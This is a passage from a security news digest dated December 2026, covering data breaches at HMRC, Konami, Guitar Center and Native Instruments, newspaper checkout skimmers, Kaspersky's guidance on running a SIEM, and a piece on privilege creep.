+There are other reports of still more skimmer attacks in recent weeks. In November, Guardio Labs said the checkout pages of 80 US newspaper websites were infected with skimmer code. All of the sites were built on the same subscription software that used the payment processor Payway. Attackers added a single line to the card submission form, causing every paper using it to serve the card stealer.
+
+### [British Tax Agency Data Breach Impacts 8.5 Million](https://www.securityweek.com/british-tax-agency-data-breach-impacts-8-5-million/)
+2026-12-21 · SecurityWeek
+Evidence: press · single source · full text
+
+> On September 1, 2023, a threat actor exploited the flaw to hack into an HMRC server and exfiltrate personal information, including names, addresses, and dates and times of contact
+
+British tax agency His Majesty’s Revenue and Customs (HMRC) has confirmed that the contact details of 8.5 million people were stolen in a 2023 data breach.
+
+The incident was publicly disclosed on Friday, when the Information Commission’s Office (the ICO, Britain’s data protection agency) announced that it has issued a reprimand to HMRC.
+
+HMRC was hacked via CVE-2017-10271, a high-severity vulnerability in the WebLogic Server Security Service (WLS Security) that was patched in October 2017.
+
+While it became aware of the security defect in March 2023, HMRC did not patch it, pending its migration from the affected data center, which was expected to be completed by December 2023.
+
+On September 1, 2023, a threat actor exploited the flaw to hack into an HMRC server and exfiltrate personal information, including names, addresses, and dates and times of contact.
+
+ICO says that, in at least one instance, the compromised data contained additional information, such as a National Insurance number.
+
+Advertisement. Scroll to continue reading.
+
+According to the ICO’s reprimand, the threat actor was active in HMRC’s environment until October 25, 2023, but remained undetected. The hacker executed malicious scripts to download personal data multiple times.
+
+The attacker also tried to move laterally by exploiting an Oracle Coherence issue (CVE-2020-2555, CVSS score of 9.8), but was unsuccessful.
+
+The ICO says the tax agency did not scan the vulnerable system or perform penetration tests before the attack.
+
+“HMRC did not detect the initial access by the threat actor or the exfiltration of personal data at the time of the incident and therefore were unable to take any action to mitigate or prevent the exfiltration of personal data that occurred as a result of the incident,” the ICO says.
+
+The commission also notes that the National Cyber Security Centre (NCSC) notified HMRC of a potential cyberattack in January 2024. The tax agency found evidence of data exfiltration on January 30 and confirmed the theft of personal information on February 5, 2024.
+
+However, HMRC never notified the 8.5 million individuals potentially affected by the data breach. The tax agency said that “the age of the data and type of attack meant that the value of the notification to the individual would be negligible.”
+
+In its report, the ICO agreed that a notification was not required under the UK GDPR, “especially given the low sensitivity of the data involved and the distress that data subjects may have experienced as a result of notification”.
+
+On Friday, HMRC publicly confirmed the data breach, saying it was accepting the ICO’s report in full.
+
+“The ICO report describes the information accessed — 8.5 million customer contact records limited to names, addresses and details of when customers had contacted us — as ‘low risk’ and acknowledges that this type of information may already have been in the public domain. No HMRC personal or business tax accounts were accessed, and we have found no evidence of fraud or financial loss to taxpayers or the Exchequer linked to this incident,” the tax agency said.
+
+### [Konami data breach may have exposed up to 2.24 million accounts dating back to 2003](https://www.helpnetsecurity.com/2026/12/21/konami-data-breach-2-24-million-accounts/)
+2026-12-21 · Help Net Security
+Evidence: press · 2 sources · full text
+
+> A cyberattack on Konami Style, the Japanese game publisher’s online store, may have exposed customer records going back to 2003
+
+A cyberattack on Konami Style, the Japanese game publisher’s online store, may have exposed customer records going back to 2003.
+
+Konami Digital Entertainment, maker of the Metal Gear and Silent Hill video games and the Yu-Gi-Oh! trading card game, said the intrusion happened on December 16 and affects up to about 2.24 million customers who registered between July 24, 2003 and the day of the attack.
+
+The registration data includes each customer’s name, date of birth, phone number, address, email address and login ID, along with purchase history showing product IDs, amounts and dates. Login passwords were not part of it, and Konami says “No credit card information was leaked.”
+
+The attacker may also have obtained up to about 6 million delivery records containing names, phone numbers and addresses. Konami counts these by transaction, based on shipping slips and similar paperwork. “Please note that the number of registered users and the number of transactions may overlap,” the notice says.
+
+The company also lists “some of the digital codes for games that have already been sold,” for PC titles and downloadable content, among the data that may have leaked. It did not say how many codes are involved or whether buyers will receive replacements.
+
+Once Konami detected the intrusion, it cut off outside access to the store, took the service offline and carried out emergency maintenance. An investigation into the cause and the extent of the damage is under way, and the company has not said how the attacker got in.
+
+The incident was reported to the Personal Information Protection Commission, Japan’s data protection regulator, on December 17. Konami plans to email affected customers at their registered addresses once the scope of the breach is known, and has promised to share any new findings.
+
+Customers are warned to watch for phone calls, emails and SMS messages from anyone posing as the company or its store. Recipients should “be extremely careful not to access any URLs, reply to any messages, or provide any personal information,” the publisher advised.
+
+A run of breaches at Japanese game companies
+
+Konami is the third Japanese game company since October to report a data breach.
+
+On October 19, Capcom detected an intrusion affecting CAPCOM ID, the account players use to sign in to its web services and some online games. The attack exposed 11,774,247 records worldwide, mostly email addresses and account details such as the IP address of the most recent sign-in.
+
+In November, SEGA disclosed that 2,196,044 newsletter email addresses were stolen from ARARA, the email delivery firm it uses for some of its mailings.
+
+### [Japanese Gaming Giant Konami Reveals Theft of Over Eight Million Records](https://www.infosecurity-magazine.com/news/japanese-game-konami-theft-eight/)
+2026-12-21 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> The latest breach can be seen in the context of a surge in incidents across Japan, potentially driven by the proliferation of AI-assisted hacking tools available to cybercriminals
+
+Konami has become the latest Japanese brand to suffer a serious data breach after the firm revealed an incident last week involving millions of customer records.
+
+The gaming giant said in a statement on December 17 that its "Konami Style" online store experienced “unauthorized access” a day earlier.
+
+“Our investigation has revealed that some customer information may have been leaked,” it continued. “We sincerely apologize for the great inconvenience and concern this has caused to our customers and all related parties.”
+
+Read more on Japanese breaches: Gaming Giant Capcom Confirms Data Breach Exposed Users’ Personal Information.
+
+Konami said that the hackers accessed customer registration information including names, dates of birth, phone numbers, email and home addresses, purchase histories (product ID, amount, date) and login IDs (excluding passwords) across 2.24 million records.
+
+They also took delivery information from around six million shipping slips, including names, phone numbers, and addresses, the company added.
+
+It’s unclear exactly how many customers were impacted as there could be overlap between registered users and number of deliveries. However, the data itself goes back as far as July 2003, Konami said.
+
+No card information was compromised, but the hackers may have been able to get hold of digital codes for games.
+
+The firm said it will email affected customers when the scope of the incident becomes clearer.
+
+“If you receive any suspicious phone calls, emails, SMS (short messages), etc., impersonating our company or related services such as ‘Konami Style,’ please be extremely careful not to access any URLs, reply to any messages, or provide any personal information,” it added.
+
+Japan’s Gaming Sector Under Fire
+
+The incident comes just over a month after Konami rival Sega revealed that 2.2 million customer email addresses were exposed as result of a third-party incident.
+
+Another local gaming firm, Capcom, revealed the compromise of players’ personal information in November 2026.
+
+The industry is a popular target for cybercriminals. Nintendo has suffered multiple incidents over the years, including the compromise of 300,000 customer accounts back in 2020.
+
+Konami has also been hit in the past: in 2013 it reported 35,000 unauthorized logins to its Konami ID Portal Site using IDs and passwords that were likely leaked from an external service provider.
+
+The latest breach can be seen in the context of a surge in incidents across Japan, potentially driven by the proliferation of AI-assisted hacking tools available to cybercriminals.
+
+Recent corporate victims include New Balance, Rakuten Securities, power giant JERA, and even cybersecurity vendor Trend Micro.
+
+Jeffrey J Coleman / Shutterstock.com
+
+### [A structured approach to SIEM operations: from onboarding log sources to detecting incidents](https://securelist.com/structured-approach-to-siem-operations/122372/)
+2026-12-21 · Securelist (Kaspersky) · Secureworks
+Evidence: first-party · single source · full text
+
+> Detection logic: a set of conditions (events, sources, context) that reveal an active threat or suspicious activity
+
+Effective monitoring in a modern SOC isn’t possible without a SIEM. This system collects telemetry, correlates events to detect threats, and centralizes logs for investigations and regulatory compliance.
+
+However, the main challenge lies in the common misconception that a SIEM is a set-it-and-forget-it tool. How effective the system is depends directly on how well it’s adapted to a specific infrastructure. Because every IT environment is dynamic and heterogeneous, tuning and evolving a SIEM never stops, and you need to plan for this at the design stage. Buying licenses and onboarding sources is only the tip of the iceberg. The real challenge is keeping the system running and making it better.
+
+In this article, we share what Kaspersky has learned from running a SIEM and how to organize the work so the system delivers real value.
+
+A short glossary:
+
+Use case: a description of a threat, the reason to look for it, and the methods for detecting it (methodologies such as the MaGMa Use Case Framework are used to structure these scenarios). One use case can involve multiple detections.
+
+Detection logic: a set of conditions (events, sources, context) that reveal an active threat or suspicious activity.
+
+Correlation rule: a SIEM technical object that implements detection logic.
+
+Alert: an automated SIEM notification of a suspected security incident, triggered by a specific detection.
+
+Security incident: a confirmed violation of information security policies or requirements, verified during initial alert analysis.
+
+Defining the task
+
+Before moving on to practice, let’s list the tasks involved in operating this system. In an ideal world, a SIEM automates and supports the relevant operational processes of a SOC:
+
+Log management
+
+Use case management
+
+Security monitoring
+
+However, our experience assessing SOC maturity shows that these processes are often either missing or not sufficiently formalized. Global SOC-CMM research confirms this (SOC Maturity Report, page 13): in most developed markets (Europe, Asia, and the Middle East), maturity levels range from 2.0 to 2.4 on a five-point scale.
+
+The most common use of a SIEM is to detect threats and generate alerts, which then go to SOC analysts for triage.
+
+Correlation rules are one way a SIEM generates alerts. These rules don’t write themselves: they have to be developed and deployed.
+
+Deployed correlation rules don’t work in isolation either. They need an event stream in which to look for signs of suspicious activity. In other words, besides configuring detection logic (correlation rules), you need to onboard event sources to the SIEM.
+
+In practice, onboarding sources and developing correlation rules form the technological foundation of SIEM operations. However, these tasks quickly raise critical questions. Leave them unanswered, and the system becomes a drain on security resources.
+
+Set and prioritize goals: which threats and attack scenarios are we trying to detect? Should we implement correlation rules for every information system in the infrastructure, or is out-of-the-box logic enough?
+
+Optimize data collection: which sources do we actually need? Should we collect every possible log just for the sake of it, or is it enough to focus on key points?
+
+Define data quality and context requirements: do events need to be enriched with infrastructure information to speed up analysis, and what’s the minimum data needed?
+
+Monitor effectiveness: how can we make sure existing rules and connected data streams are still relevant and haven’t silently stopped working as the IT environment changes?
+
+Manage results: what happens to an event after a correlation rule triggers, and how do we bridge the gap between threat detection and actual response?
+
+The security incident detection lifecycle can be represented as a diagram — see the figure below. It’s built on two closely linked elements: telemetry and detection logic. Beyond the basic configuration, all SIEM elements require ongoing work: they need to be enriched with context and checked for effectiveness, and their results need to be saved and reused.
+
+Tasks related to SIEM artifacts
+
+Without a systematic approach to these tasks, SOCs are slower to mature. Without clear effectiveness criteria and procedures, the team pulls in different directions and the whole system delivers less. Engineers onboard sources without knowing which rules analysts need. Rules are written ad hoc to put out immediate fires, and response operates separately from monitoring.
+
+To streamline SIEM management and start measuring effectiveness, you need a methodological foundation. The next section covers the principles for building this foundation and for defining requirements for data sources and correlation rules.
+
+How to bring order to SIEM operations: a step-by-step approach
+
+Step one. The foundation. What to collect and detect?
+
+This is a classic chicken-and-egg dilemma, where the processes depend on each other. To write security analytics rules, you need logs. To know which logs to collect, you need to know your security risks.
+
+Biology has a clear evolutionary answer to this riddle. In security, we recommend starting with an iterative approach. The idea is to deploy rules for relevant threats that your existing event sources can already cover.
+
+Evaluate your choice of log sources (what to collect) and analytics rules (what to detect) against two criteria:
+
+Threat relevance. This narrows your focus and ties the SIEM’s work to the threats that matter for your specific perimeter. Don’t try to configure the SIEM to track every hacking technique. Instead, focus on threats specific to your vulnerabilities, architecture, and technologies, as well as on the threat actors who are likely to target you.
+
+Technical feasibility of detection. This criterion helps you optimize the SIEM configuration. It makes sense to start with what delivers quick wins at minimal cost. Complex tasks are structured, prioritized, and moved to the backlog. These include tasks that require deploying new sources (for example, security tools), additional configuration of systems or infrastructure, or developing normalizers.
+
+Steps:
+
+Rank the relevant threats by criticality.
+
+Develop detection use cases and define possible detections.
+
+Prioritize your detections by how hard they are to implement. For example, it’s sometimes easier to replace 30 highly specific web server rules with a single rule that detects anomalous account behavior.
+
+Identify the data sources that already exist in your infrastructure and can support the detections. Select the highest-priority sources.
+
+Compile the final list of tasks for onboarding sources and developing correlation rules.
+
+This approach takes significant effort and ties threat analysis to SIEM configuration. For an example of this work, see Developing and Prioritizing a Detection Engineering Backlog Based on MITRE ATT&CK.
+
+Tip: if you don’t have a dedicated threat intelligence team to analyze threats from scratch, use baseline sets from industry standards or ready-made vendor rule packs.
+
+You can start with the following list:
+
+Authentication and account management anomalies: password brute-forcing, privilege changes, account unlocks, remote access, activity outside working hours, and so on
+
+Reconnaissance: various network scanning techniques, user enumeration, service discovery, vulnerability scanning, configuration discovery, and so on
+
+Detection by indicators of compromise: communication with a malicious resource, malware downloads, receiving or distributing a phishing URL, and so on
+
+Alerts from security tools: antivirus software, intrusion detection and prevention systems, endpoint protection systems, and so on
+
+Health status messages from security tools
+
+As for ready-made vendor sets, the correlation rule pack for Kaspersky SIEM, for example, ships with more than 700 rules covering Windows, Linux, DNS, and network infrastructure. This is an excellent starting point.
+
+How to prioritize event sources
+
+The main criterion is the volume and value of the information a source provides. In this context, sources can be divided into the following three broad groups, in descending order of priority:
+
+Widely used infrastructure components and security tools: operating systems, Active Directory, proxies, firewalls, VPNs, EDR, DLP, and other security tools. These sources provide the most information or ready-made alerts from built-in analytics.
+
+Specialized services and infrastructure environments: DNS, email, DHCP, NetFlow, and development, virtualization, and containerization tools.
+
+Application layer and business applications: databases, business applications, and the company’s internal information and IT systems.
+
+Once you’ve identified these systems and listed the sources you can onboard, prioritize them further by the following:
+
+Connection parameters: how the source transmits events, whether you can choose the transmission format, and whether the collector for the source needs to be isolated. This parameter determines the overall complexity of obtaining the data.
+
+Required source configuration: whether auditing must be configured on the source and how difficult it is to replicate these settings across the entire infrastructure.
+
+Normalization complexity: whether an out-of-the-box parser exists for the source or a custom normalizer needs to be developed, how complex this task will be, and what resources it will require.
+
+The highest-priority sources are those that provide the most useful telemetry about activity in the infrastructure and don’t require significant resources to onboard. These sources usually belong to the first group described above. At this stage, you can write this list into the deployment requirements, especially if the number of sources to onboard within the project is limited.
+
+Step 1 result: two interrelated backlogs
+
+Prioritized list of event sources, ranked by onboarding complexity – including those that still need to be deployed
+
+Prioritized list of detections – rules, algorithms, signatures, and conditions – ranked by threat criticality and implementation complexity
+
+Note: These lists are used for the initial SIEM configuration and for further evolution within the log management and detection engineering processes. You can find a description of detection engineering in Streamlining Detection Engineering in Security Operation Centers. We recommend updating these lists at least once a year.
+
+Step two. Context enrichment
+
+Without context, events and alerts are often useless. Enrichment with additional information should be performed at two levels: for the event stream and for objects in detections.
+
+Event stream enrichment
+
+Consider an example: we onboard the Windows Security event log and receive event 4688: A new process has been created. Which artifacts of this event can be enriched?
+
+The host where the event occurred: asset criticality, vulnerabilities, running services, involvement in business processes, operating system, and installed software. This helps prioritize detection and reduce false positives.
+
+The account involved in suspicious activity: membership in critical groups, administrative privileges, account owner details, and the employee’s role and job title. This helps determine the severity of the activity and the potential risk.
+
+Lookup values: information in Windows events may be encoded and not always easy to understand, but lookup tables can convert it into a human-readable form. For example, the value %%1937 in the Token Elevation Type field means that the process was launched through Run as Administrator or the user belongs to a group with administrative privileges, while %%1938 means that the process doesn’t require administrative privileges to run.
+
+The next step is to identify what data from systems across the protected infrastructure can enrich these artifacts. The most widely applicable context for an event stream includes the following:
+
+Asset information (criticality, owner, and software) comes from an inventory database, which can be integrated with the SIEM.
+
+Account information (privileges, group membership) comes from Active Directory. Kaspersky SIEM, for example, pulls it through LDAP integration.
+
+Internal DNS data (to map IP addresses to FQDNs) can be obtained through integration with a DNS server. It’s mainly used to determine a host name from its IP address. This is especially useful if the organization has a standard naming convention, because it lets you extract additional context from the names.
+
+Indicator reputation (URLs, IP addresses, and hashes) comes from threat intelligence providers. For example, Kaspersky Threat Data Feeds provides 15 data feeds that can be used to analyze SIEM events.
+
+Lookup values help clarify existing information or add more, as described above. The most common options are as follows:
+
+Geodata for events with external IP addresses
+
+System field decoding: replacing machine codes with human-readable names to make the analyst’s job easier
+
+Once we’ve compiled a list of event artifacts and identified the available enrichment options, we have a list of contextual information sources that need to be integrated with the SIEM.
+
+Important: this enrichment must be performed at collection time so that the context can be used directly in the detection logic. In practice, there are two different approaches:
+
+Event enrichment (described here): an event arrives, context is added to it automatically, and only then does the correlation rule trigger, taking the new data into account.
+
+Alert enrichment (covered below): An event arrives, the rule triggers, and an alert is created. Additional data for the analyst is then pulled into the alert.
+
+The key difference: with event enrichment, everything is automatic. With alert enrichment, the analyst often runs integrations manually, as needed, to speed up the investigation.
+
+Result of the “Event stream enrichment” stage: a list of systems for enriching the event stream (CMDB, Active Directory, DNS, and threat intelligence) that must pass context to the SIEM in real time.
+
+Enriching objects in detections (integrations for investigations)
+
+The same procedure can be applied to detections. Even if the detections haven’t been implemented yet, we can identify the main objects that appear in them and plan in advance where to get additional context when an alert fires. MITRE D3FEND (the Artifacts section) works well as a cheat sheet. Typical objects that require additional context and in-depth analysis:
+
+Account
+
+Host (file system, registry, scheduled tasks, and processes)
+
+Network connection
+
+How do we get a list of integrations from this? We take each identified object and ask: “Which external system can give us important information about the state of this object when an alert fires?” For each object, determine whether you can get extended information about its state:
+
+Open ports, to assess the attacker’s options for lateral movement.
+
+Properties of the file involved (name, path, size, extension, whether it’s signed, and whether it’s executable), to analyze interactions with suspicious objects.
+
+Status and management capabilities of security tools, to check whether security agents are disabled, so you can enable them and start a scan if needed.
+
+Extended account data (owner, working hours, vacation schedule, location, and so on), to confirm the anomaly.
+
+Vulnerabilities on the host (requesting the current list), to record attempts to exploit them.
+
+Context on threats and threat groups (from threat intelligence platforms): in addition to indicators of compromise, the SIEM can be integrated with a threat intelligence platform (TIP) to get information about threat groups, the software they use, and their techniques. This helps determine where to look next for evidence that confirms the incident.
+
+These objects and the queries to them will later be useful for developing response playbooks. For details on this approach, see Developing an Incident Response Playbook.
+
+Result of the “Enriching objects in detections” stage: a list of SIEM integrations with external systems that the SIEM or an analyst will query after the fact, once an alert has fired. Unlike ingest-time enrichment sources, which continuously supply data for the entire event stream (for example, lists of administrators), these integrations work on demand. They let an analyst get context on a specific incident object in one click. For example, an analyst can request the list of vulnerabilities for a single suspicious host, without having to load data for the entire infrastructure into the SIEM first.
+
+Step 2 result
+
+After the first two steps, we have the core of a structured approach: four interrelated lists.
+
+A prioritized list of event sources (what we collect)
+
+A prioritized list of detections (how we analyze it)
+
+A list of contextual information sources (what we use to supplement raw logs at ingestion)
+
+A list of SIEM integrations with external systems (where we go for deep context after an alert)
+
+These lists aren’t built to cover as many available sources and rules as possible. They’re based on the business’s actual threat protection needs. You can use them to plan a SIEM deployment, assess the current state of the system, or build a task list for its further development.
+
+Step three. Quality control
+
+The goal of quality control is to make sure that existing configurations stay effective as we carry out our plans, onboarding new sources and developing new detection logic.
+
+We recommend using the following methods to check the state of the system:
+
+Trigger monitoring. Collecting statistics on unique triggers of a single correlation rule. If a rule generates 20 alerts per second, its logic is most likely flawed and needs to be refined – for example, by adding exclusions.
+
+Source monitoring. A Windows source can send, say, 100 EPS (events per second) when the collector has 100 hosts behind it. In the big picture, a drop to 90 EPS can be mistaken for a normal daily fluctuation, when it may actually indicate problems with 10 hosts, such as a lost connection or an audit settings failure. What if those 10 hosts are the most critical servers? For this reason, we recommend monitoring both the total flow from the collector and the individual flows from the most critical systems.
+
+Normalization checks. This is especially important for custom (non-out-of-the-box) parsers. Onboarded sources are updated independently of the SIEM, and these updates can change the event logging schema. The new schema may not match the existing normalization rules. As a result, the event is no longer parsed into the expected data model in the SIEM, and the correlation rule simply stops triggering.
+
+Use of exclusions. Exclusions help you tune detection and reduce the number of false positives. Exclusions are set up as additional conditions in the form of static filters or dynamic active lists, where exclusions are added and removed automatically according to specified criteria.
+
+Alert suppression and emergency rule shutdown. Alert suppression blocks duplicates for matching entities: for example, 100 failed authentication attempts by one user from one IP address are collapsed into one alert. However, suppression doesn’t work during an alert storm across different entities, caused, for example, by a vulnerability scanner or a rule error affecting thousands of hosts. In this case, an emergency rule suspension is needed once a global threshold is exceeded. The suspension can be short-term or long-term. However, keep in mind that a mass attack (ransomware, for example) also affects many different entities, and an attacker can deliberately generate noise to get the detection disabled. For this reason, every such shutdown must trigger a notification to an administrator or SOC analyst.
+
+Alert triage
+
+Initial alert handling deserves separate mention. It must be built into the overall security incident detection workflow – if the SIEM is used for this purpose.
+
+Key SIEM settings at this stage are as follows:
+
+Alert lifecycle configuration. This configuration lets you assign alerts to specific employees, give alerts different statuses – at a minimum, New, In progress, and Closed – and group related alerts into a single security incident.
+
+Rule trigger notification configuration. Depending on the shift schedule, operators and analysts must be able to receive timely information about rule triggers by email, in messaging apps, or through push notifications in the IRP console. To shorten response time and meet the SLA, notifications can be duplicated across several communication channels.
+
+Step 3 result
+
+Configured SIEM health dashboards, a procedure for handling exclusions, and an approved SLA for triage.
+
+Step four. Managing results
+
+The final part of the approach is to integrate the SIEM into overall security processes. There are two main ways to do this: the SIEM as a repository of structured information, where adjacent systems request data as needed, and the SIEM as part of the security incident management process, where the system itself sends data to other platforms, such as an IRP or SOAR platform, as threats are detected.
+
+Whichever way you choose, you need to address the following:
+
+Retention policy. The policy depends on the resources available for storage, as well as regulatory and legal requirements. The longer you retain data, the better you can investigate security incidents and hunt for threats retroactively. It’s also worth considering whether the solution lets you flexibly configure retention periods for different data streams. Events from a source that sends 10,000 events per day can be kept for longer. A stream from a high-load source with 10,000 events per second should either be pre-filtered or kept for a shorter time. Avoid a one-size-fits-all retention setting. Instead, differentiate retention by stream — for example, 30 days for high-load collectors and 1 year for medium-load streams.
+
+Options for sending data to third-party systems. Decide in advance whether external systems will query the SIEM for information – for example, to retrieve additional events during an investigation – or whether periodic exports of alerts or confirmed security incidents in the required format are enough. To exchange information, you can use the SIEM API, syslog, HTTP, SNMP, or file export (XML, JSON, CSV).
+
+These settings have little effect on threat detection mechanisms. However, they need attention during deployment and operations, because they largely determine how effective the SIEM is within the overall cybersecurity program. For example, if the storage overflows and the system stops accepting new events or starts discarding the oldest ones, you may one day find there’s no data left to investigate an incident.
+
+Step 4 result
+
+An approved data retention policy that accounts for stream criticality and load, and configured integration channels with the security ecosystem (to pass SIEM results to adjacent systems).
+
+Checklist
+
+Use this checklist to apply the structured approach and stay on track while operating your SIEM.
+
+Step 1. Foundation (what to collect and detect)
+
+Identify relevant threats and prioritize them by criticality.
+
+Create a list of use cases for these threats, along with possible associated detections.
+
+Prioritize the detections by implementation complexity.
+
+Identify the sources that make these detections possible, and single out those already present in your infrastructure.
+
+Prioritize the selected sources (by connection parameters, required audit configuration, and normalization complexity).
+
+Create a final list of tasks for onboarding sources and developing correlation rules. For a quick start, you can use a ready-made rule pack for Kaspersky SIEM.
+
+Step 2. Context enrichment
+
+Analyze the events that will come from the source systems.
+
+Compile a list of event artifacts (host, account, URL, IP address, hash, and so on).
+
+Determine what additional information can be obtained for these artifacts.
+
+Identify the systems that can provide additional information about these artifacts.
+
+Compile a list of SIEM integrations to enrich the event stream, based on the systems available in your infrastructure.
+
+Do the same for the alerts you expect to generate, so that you get context after the detection logic is triggered. MITRE D3FEND can serve as a cheat sheet.
+
+Step 3. Quality control
+
+Define data flow monitoring mechanisms to check that sources are operating and normalization is correct: tracking event volume in EPS, detecting when critical hosts go offline, and catching parsing failures after updates.
+
+Set up tools to monitor and tune correlation rules and maintain detection quality: collecting trigger statistics, managing exclusions, suppressing duplicates, and enabling emergency shutdown of noisy rules.
+
+Build processes to manage the alert lifecycle during initial analysis: assigning owners and statuses, merging alerts into incidents, and configuring notifications to meet SLAs.
+
+Adopt additional practices for assessing effectiveness, such as those described in Assessing SIEM Effectiveness.
+
+Step 4. Managing results
+
+Develop a policy for retaining events and alerts in the SIEM. Take into account source criticality, the value of historical data for investigating security incidents, event stream volume, and regulatory requirements.
+
+Define scenarios for integrating the SIEM into overall cybersecurity processes. Decide where, in what format, and through which channels the system’s output should be delivered.
+
+### [Guitar Center Data Breach Hits Nearly 4.4 Million People](https://www.securityweek.com/guitar-center-data-breach-hits-nearly-4-4-million-people/)
+2026-12-21 · SecurityWeek
+Evidence: press · single source · full text
+
+> The available breach disclosures provide no information on the cause or duration of the incident, whether it involved online or in-store transactions, or whether other brands...
+
+US musical instrument retailer Guitar Center has disclosed a data breach that may affect nearly 4.4 million individuals.
+
+Guitar Center shared the number with the Oregon Department of Justice. According to the Oregon filing, the incident was detected on November 27 and reported to state authorities on December 16.
+
+A filing in Massachusetts, where roughly 120,000 residents are affected, shows that the compromised data includes payment card information.
+
+Massachusetts authorities specifically confirmed the exposure of payment card numbers, with no indication that Social Security numbers or driver’s license numbers were compromised.
+
+A separate notice filed with the Vermont attorney general, covering more than 8,600 residents, lists financial account codes and credit and debit card information among the compromised data.
+
+The available breach disclosures provide no information on the cause or duration of the incident, whether it involved online or in-store transactions, or whether other brands were affected.
+
+Advertisement. Scroll to continue reading.
+
+The company has been contacted for additional information, and this article will be updated if it responds.
+
+SecurityWeek has not seen any cybercrime group publicly claiming responsibility for the breach.
+
+### [From privilege creep to cyber breach](https://www.csoonline.com/article/4263163/from-privilege-creep-to-cyber-breach.html)
+2026-12-21 · CSO Online
+Evidence: press · single source · full text
+
+> When a user account is compromised, the attacker can potentially gain the same level of file access as the legitimate account holder
+
+When a user account is compromised, the attacker can potentially gain the same level of file access as the legitimate account holder. Granted, additional authentication and restrictions can limit the scope for exposure, but permissions are a significant factor in determining what the attacker can reach.
+
+It’s ironic that even for legitimate users, some of their access rights may no longer be needed or deemed secure. As a result, the impact of a breach depends, at least in part, on decisions made well before the account was compromised. In fact, these vulnerabilities can be years in the making.
+
+Ideally, a CISO needs visibility into who can reach sensitive data to identify unnecessary access before it becomes a security incident. In complex organizations with thousands of employees, contractors, partners and other authorized stakeholders, maintaining that visibility (and acting on it) can be a significant challenge.
+
+The permissions blind spot
+
+It’s almost inevitable that access permissions will accumulate over time like growth rings on a tree. Known as privilege creep, this can happen in a variety of circumstances, such as when a user changes role or gains access to files for a project that has since ended. Temporary access may also remain in place after a colleague returns from leave. In other cases, a user may be added to a group or a shared folder without anyone reviewing whether they still need access granted through an earlier membership.
+
+Elsewhere, users may be given emergency access privileges that should be revoked but, for whatever reason, remain active. Whatever the root cause of this accretion, as data is copied or moved, permissions can become harder to trace, and sensitive information may remain accessible to people who no longer need it. Unless security teams can access a current view of who can access what, they can’t identify where unnecessary access could increase the impact of a compromised account.
+
+Anecdotally, many people will be familiar with examples of colleagues retaining access to systems or information after moving into a different role. Empirically, there is evidence to back this up, with a 2025 survey finding that 73.9% of respondents agreed that some people in their organizations had access to systems or applications they did not need, or had overly permissive accounts that created unnecessary risk.
+
+Who needs access and why?
+
+Assessing where the risks are and what action needs to be taken to improve security requires business context. While the security team can identify who has access to a set of files, it may not know why that access was originally granted. This is where the data owner plays an important role by helping determine which files are used and which people need them for their current work.
+
+This gives the security team a basis for reviewing permissions that appear unnecessary before changing them. Involving the owner also helps prevent the removal of access that is still needed for occasional tasks.
+
+Where access no longer serves a business purpose, it can be removed. This reduces the amount of information that may be available through an affected account. Should that account later be compromised, the attacker’s reach is limited by the permissions that remain in place.
+
+The change then needs to be verified, as removing an individual permission, for example, may not eliminate access if the user can still access the same files through a group. A follow-up review of the account’s effective access can confirm whether the change has had the intended result.
+
+The point is that data and the access rights businesses provide have a lifecycle. Without insight into who can access what and, equally important, when that access should end, there’s inherent vulnerability.
+
+These checks and balances need to be an ongoing process. New data keeps appearing, existing files are copied or moved, and people’s responsibilities change. Permissions that are appropriate today may need to be reviewed again as the context changes.
+
+The same applies when data is restored from an archive. A common and costly mistake is to bring back the access permissions that were in place when the data was archived. A lot can change between archiving and restoring. Users may have changed roles or left the company. Business policies may have been rewritten, and new regulations may apply. Restored data should get permissions based on who needs access now, not on who had access then.
+
+For the CISO, the objective should be to maintain enough visibility to identify unnecessary access and act on it before an incident occurs. That creates a stronger basis for limiting the potential exposure should an account be compromised.
+
+### [Native Instruments discloses customer data breach caused by an unrevoked credential](https://www.helpnetsecurity.com/2026/12/21/native-instruments-data-breach/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> Native Instruments is emailing customers who may be affected by a data breach involving their account information, the music technology company disclosed
+
+Native Instruments is emailing customers who may be affected by a data breach involving their account information, the music technology company disclosed.
+
+The Berlin-based firm is behind music production and DJ tools such as Kontakt, Maschine and Traktor.
+
+“On 1 December 2026, Native Instruments identified that a technical access credential belonging to a related party had been used to copy a limited set of customer account information from our systems without authority. The credential had not been deactivated when that individual’s personal access was withdrawn. It has since been revoked and removed,” the company wrote.
+
+In emails sent to affected customers, Native Instruments said the copying took place in November and that, depending on the account, the information may have included names, postal addresses, email addresses and Native Instruments license serial numbers.
+
+The company has not said how many customers were affected, who the related party is, or when that person’s access was withdrawn.
+
+Payment data and passwords not involved
+
+According to the company’s investigation to date, the copied data does not include payment card or bank account details, passwords or login credentials. None of it falls under Article 9 of the GDPR, the EU’s category for especially sensitive personal information such as health records, religious beliefs, ethnic origin and biometric data.
+
+Customer accounts were not accessed, the company added, and products, licenses, subscriptions and billing are unaffected.
+
+“We have no evidence, or reason to believe any unwarranted use of the data has or will occur,” Native Instruments noted.
+
+The company has tracked down where the copied data is held and asked for it to be deleted, a step it is still verifying. The incident has been reported to the competent data protection authority, and Native Instruments is reviewing why the credential was left active and changing the process that allowed it.
+
+Customers are warned in the emails that the most likely result is unsolicited marketing contact, though someone could also use their names and contact details to make a message look more convincing.
+
+“Treat unexpected messages about your Native Instruments account with care, particularly any that ask you to enter or confirm payment details,” the company advised. “We will never ask you to do that by email.”
+
+### [Konami Data Breach May Affect 2.2 Million Records](https://www.securityweek.com/konami-data-breach-may-affect-2-2-million-records/)
+2026-12-21 · SecurityWeek
+Evidence: press · single source · full text
+
+> The data breach, the company says, occurred on December 16, when a threat actor gained unauthorized access to data associated with the Konami Style online store
+
+Japanese entertainment giant Konami has disclosed a data breach potentially impacting 2.24 million user account records.
+
+Konami builds and sells video games, including Castlevania, eFootball, and Metal Gear, runs arcade operations, and develops gaming machines and casino management systems for global markets. It also operates fitness clubs in Japan.
+
+The data breach, the company says, occurred on December 16, when a threat actor gained unauthorized access to data associated with the Konami Style online store.
+
+According to Konami’s incident notice, the hackers likely stole customer registration information from the service. The data ranges from July 24, 2003, to December 16, 2026.
+
+The compromised data includes names, addresses, phone numbers, email addresses, dates of birth, purchase histories (including product IDs, amounts, and dates), and login IDs. The attackers did not access account passwords, the company says.
+
